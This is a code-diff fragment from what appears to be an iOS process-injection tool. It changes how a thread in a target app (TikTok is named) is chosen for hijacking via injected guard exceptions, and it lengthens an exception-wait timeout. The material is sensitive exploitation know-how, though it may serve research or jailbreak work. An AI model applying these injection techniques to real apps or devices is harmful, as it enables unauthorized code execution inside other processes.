@@ -12212,32 +12212,49 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     }
     /* UAF fix: a TH_RUN thread can exit mid-injection, so its element is
      * freed before the AST write and the zone trips "element modified after
-     * free".  Parked timer-armed waiters are stable (they only wake to
-     * service a pending AST_GUARD then re-wait) and, per run data, DO fire
-     * the first trap.  Prefer timer-report > timer-plain/armed, and treat a
-     * runnable thread as an absolute last resort only when no waiter exists. */
-    if (timerReportThread) {
-        selectedThread = timerReportThread;
-        selectedPrev = timerReportPrev;
-        selectedCtid = timerReportCtid;
-        selectedState = timerReportState;
-        selectedScore = 3;
-        targetPick = "latest-timer-report";
-        RCLog(logger,
-              @"RC DUO THREADS latest_timer index=%u report=1 thread=0x%016llx ctid=0x%x state=0x%x",
-              timerReportIndex, (unsigned long long)selectedThread,
-              selectedCtid, selectedState);
-    } else if (timerPlainThread || timerThread) {
-        BOOL plain = timerPlainThread != 0;
-        selectedThread = plain ? timerPlainThread : timerThread;
-        selectedPrev = plain ? timerPlainPrev : timerPrev;
-        selectedCtid = plain ? timerPlainCtid : timerCtid;
-        selectedState = plain ? timerPlainState : timerState;
+     * free".  The original thread is now kept parked through the synthetic
+     * TRO dance (~1 min), so never pick a run-loop/UI-critical TH_WAIT_REPORT
+     * thread (indices 1..2 in TikTok hung the UI).  Prefer the newest plain
+     * timer-armed waiter at index >= 3; fall back to newer report waiters,
+     * then generic timer waiters, and keep runnable as a last resort. */
+    BOOL havePlain = timerPlainThread != 0 && timerPlainIndex >= 3;
+    BOOL haveReport = timerReportThread != 0 && timerReportIndex >= 3;
+    BOOL haveTimer = timerThread != 0 && timerIndex >= 3;
+    if (havePlain) {
+        selectedThread = timerPlainThread;
+        selectedPrev = timerPlainPrev;
+        selectedCtid = timerPlainCtid;
+        selectedState = timerPlainState;
         selectedScore = 2;
-        targetPick = plain ? "latest-timer-plain" : "latest-timer-armed";
+        targetPick = "latest-timer-plain";
         RCLog(logger,
               @"RC DUO THREADS latest_timer index=%u report=0 thread=0x%016llx ctid=0x%x state=0x%x",
-              plain ? timerPlainIndex : timerIndex,
+              timerPlainIndex, (unsigned long long)selectedThread,
+              selectedCtid, selectedState);
+    } else if (haveReport || haveTimer) {
+        BOOL report = haveReport;
+        selectedThread = report ? timerReportThread : timerThread;
+        selectedPrev = report ? timerReportPrev : timerPrev;
+        selectedCtid = report ? timerReportCtid : timerCtid;
+        selectedState = report ? timerReportState : timerState;
+        selectedScore = 3;
+        targetPick = report ? "latest-timer-report" : "latest-timer-armed";
+        RCLog(logger,
+              @"RC DUO THREADS latest_timer index=%u report=%d thread=0x%016llx ctid=0x%x state=0x%x",
+              report ? timerReportIndex : timerIndex, report,
+              (unsigned long long)selectedThread, selectedCtid,
+              selectedState);
+    } else if (timerReportThread || timerThread) {
+        BOOL report = timerReportThread != 0;
+        selectedThread = report ? timerReportThread : timerThread;
+        selectedPrev = report ? timerReportPrev : timerPrev;
+        selectedCtid = report ? timerReportCtid : timerCtid;
+        selectedState = report ? timerReportState : timerState;
+        selectedScore = 3;
+        targetPick = report ? "early-timer-report" : "early-timer-armed";
+        RCLog(logger,
+              @"RC DUO THREADS latest_timer index=%u report=%d early=1 thread=0x%016llx ctid=0x%x state=0x%x",
+              report ? timerReportIndex : timerIndex, report,
               (unsigned long long)selectedThread, selectedCtid,
               selectedState);
     } else if (runnableThread) {
@@ -12582,7 +12599,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued",
           RCASTGuard, guardCode);
 
-    if (!RCWaitException(exceptionPort, &firstException, 45000,
+    if (!RCWaitException(exceptionPort, &firstException, 60000,
                          &operationError, @"target EXC_GUARD")) {
         goto cleanup;
     }
